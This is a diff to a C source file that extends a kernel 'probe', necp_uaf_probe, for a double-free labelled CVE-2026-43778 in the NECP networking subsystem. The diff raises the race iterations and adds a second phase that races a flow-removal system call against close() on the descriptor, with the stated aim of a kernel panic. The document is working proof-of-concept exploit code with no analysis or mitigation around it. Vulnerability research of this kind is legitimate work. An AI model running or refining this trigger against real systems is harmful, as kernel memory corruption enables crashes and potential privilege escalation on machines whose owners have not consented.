@@ -1871,6 +1871,13 @@ static void *necp_thr_client(void *arg)
     return NULL;
 }
 
+static void *necp_thr_close(void *arg)
+{
+    int *fdp = (int *)arg;
+    close(*fdp);
+    return NULL;
+}
+
 static void necp_uaf_probe(void)
 {
     printf("[i] necp: CVE-2026-43778 dual-free probe start\n");
@@ -1911,9 +1918,10 @@ static void necp_uaf_probe(void)
         return;
     }
 
-    // race loop: client + K flows, then REMOVE_FLOW x2 vs REMOVE
+    // race loop A: client + K flows, then REMOVE_FLOW x2 vs REMOVE
     const int K = 12;
-    const int ITERS = 800;
+    const int ITERS = 1500;
+    const int ITERS2 = 1500;
     int ok_add = 0, ok_flow = 0;
     int rc_flow0 = 0, rc_flow1 = 0, rc_rem = 0;
     volatile int go = 0;
@@ -1962,10 +1970,52 @@ static void necp_uaf_probe(void)
                    it + 1, ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem);
     }
 
-    printf("[i] necp: done iters=%d adds=%d flows=%d rf0=%d rf1=%d rm=%d\n",
+    printf("[i] necp: phaseA done iters=%d adds=%d flows=%d rf0=%d rf1=%d rm=%d\n",
            ITERS, ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem);
-    sum_line("necp: dual-free race done adds=%d flows=%d rf=%d/%d rm=%d - PANIC=hit",
-             ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem);
+
+    // phase B: REMOVE_FLOW racing close(fd) - destroy path frees ALL
+    // registrations of the client; a flow unlink in flight is the classic
+    // dual-free shape. Fresh necp fd per iter, one client + 4 flows.
+    int b_add = 0, b_flow = 0, b_rf = 0, b_bad = 0;
+    for (int it = 0; it < ITERS2; it++) {
+        int f2 = (int)syscall(SYS_NECP_OPEN, 0);
+        if (f2 < 0) break;
+        uint8_t c[16]; memset(c, 0, sizeof(c));
+        rc = (int)syscall(SYS_NECP_CLIENT_ACT, f2, NECP_ACT_ADD,
+                          c, sizeof(c), params, sizeof(params));
+        if (rc != 0) { close(f2); continue; }
+        b_add++;
+        uint8_t fids[4][16]; int nf = 0;
+        for (int k = 0; k < 4; k++) {
+            struct necp_add_flow_req r; memset(&r, 0, sizeof(r));
+            rc = (int)syscall(SYS_NECP_CLIENT_ACT, f2, NECP_ACT_ADD_FLOW,
+                              c, sizeof(c), &r, sizeof(r));
+            if (rc != 0) break;
+            memcpy(fids[nf++], r.registration_id, 16);
+        }
+        b_flow += nf;
+        if (nf < 1) { close(f2); continue; }
+
+        necp_race_t a = { f2, {0}, &go, 0 };
+        memcpy(a.id, fids[nf-1], 16);
+        pthread_t ta, tc;
+        go = 0;
+        pthread_create(&ta, NULL, necp_thr_flow, &a);
+        pthread_create(&tc, NULL, necp_thr_close, &f2);
+        go = 1;
+        pthread_join(ta, NULL);
+        pthread_join(tc, NULL);
+        if (a.rc == 0) b_rf++;
+        if (a.rc != 0 && a.rc != -1) b_bad++;
+        if ((it % 200) == 199)
+            printf("[i] necp: B it=%d adds=%d flows=%d rf=%d bad=%d\n",
+                   it + 1, b_add, b_flow, b_rf, b_bad);
+    }
+
+    printf("[i] necp: phaseB done iters=%d adds=%d flows=%d rf=%d bad=%d\n",
+           ITERS2, b_add, b_flow, b_rf, b_bad);
+    sum_line("necp: dual-free race done A(adds=%d flows=%d rf=%d/%d rm=%d) B(adds=%d flows=%d rf=%d bad=%d) - PANIC=hit",
+             ok_add, ok_flow, rc_flow0, rc_flow1, rc_rem, b_add, b_flow, b_rf, b_bad);
     close(fd);
 }
 
